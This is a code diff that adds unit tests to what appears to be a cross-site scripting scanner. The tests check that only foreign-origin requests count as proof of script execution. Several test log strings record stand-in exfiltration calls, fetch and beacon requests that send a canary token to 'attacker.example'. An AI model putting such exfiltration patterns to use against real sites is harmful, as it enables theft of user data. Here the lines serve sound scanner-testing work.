@@ -332,5 +332,48 @@ class NoBrowserScanTests(unittest.TestCase):
         self.assertIn("tok", P.canaryize("<script>alert('__M__')</script>", "tok"))
 
 
+class ExecProofOriginTests(unittest.TestCase):
+    """fetch/beacon proof must be a foreign-origin exfil, not the app's own
+    same-site request carrying the reflected canary (regression: expasy.org
+    search echoed the term into /api/...?query= and produced a false CONFIRMED).
+    """
+
+    TOK = "zqdeadbeef"
+
+    def _count(self, logs, page_host):
+        return len(xf_browser._exec_logs(logs, self.TOK, page_host))
+
+    def test_alert_is_proof(self):
+        self.assertEqual(self._count(["alert:" + self.TOK], "www.example.org"), 1)
+
+    def test_same_origin_fetch_is_not_proof(self):
+        logs = ["fetch:https://www.example.org/api/search?query=%3Csvg%3E|None"]
+        self.assertEqual(self._count(logs, "www.example.org"), 0)
+
+    def test_relative_fetch_is_not_proof(self):
+        logs = ["fetch:/api/search?query=" + self.TOK + "|None"]
+        self.assertEqual(self._count(logs, "www.example.org"), 0)
+
+    def test_sibling_subdomain_fetch_is_not_proof(self):
+        logs = ["fetch:https://api.example.org/x?q=" + self.TOK]
+        self.assertEqual(self._count(logs, "www.example.org"), 0)
+
+    def test_foreign_origin_fetch_is_proof(self):
+        logs = ["fetch:https://attacker.example/c?" + self.TOK + "|None"]
+        self.assertEqual(self._count(logs, "www.example.org"), 1)
+
+    def test_foreign_beacon_is_proof(self):
+        logs = ["beacon:https://attacker.example/b?" + self.TOK]
+        self.assertEqual(self._count(logs, "www.example.org"), 1)
+
+    def test_missing_page_host_is_conservative(self):
+        logs = ["fetch:https://api.example.org/x?" + self.TOK]
+        self.assertEqual(self._count(logs, ""), 0)
+
+    def test_multipart_suffix_same_site(self):
+        logs = ["fetch:https://api.example.co.uk/x?" + self.TOK]
+        self.assertEqual(self._count(logs, "www.example.co.uk"), 0)
+
+
 if __name__ == "__main__":
     unittest.main()
